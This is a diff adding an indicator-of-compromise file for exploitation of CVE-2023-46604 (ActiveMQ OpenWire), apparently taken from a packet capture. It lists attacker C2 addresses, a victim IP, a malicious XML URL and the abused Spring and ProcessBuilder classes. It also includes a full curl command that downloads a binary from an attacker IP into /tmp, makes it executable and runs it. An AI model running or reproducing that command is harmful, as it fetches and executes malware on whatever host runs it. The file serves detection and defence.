@@ -1,0 +1,15 @@
+# OpenWire PCAP IOC — CVE-2023-46604
+C2_1=146.190.21.92:8000
+C2_2=128.199.52.72
+VICTIM=134.209.197.3
+EXPLOIT_PORT=61616
+XML_URL=http://146.190.21.92:8000/invoice.xml
+PAYLOAD_URL=http://128.199.52.72/docker
+PAYLOAD_PATH=/tmp/docker
+DOWNLOAD_CMD=curl -s -o /tmp/docker http://128.199.52.72/docker; chmod +x /tmp/docker; ./tmp/docker
+USER_AGENT_1=Java/11.0.21
+USER_AGENT_2=curl/7.68.0
+SPRING_CLASS=org.springframework.context.support.ClassPathXmlApplicationContext
+EXEC_CLASS=java.lang.ProcessBuilder
+CVE=CVE-2023-46604
+VULN_METHOD=BaseDataStreamMarshaller.createThrowable
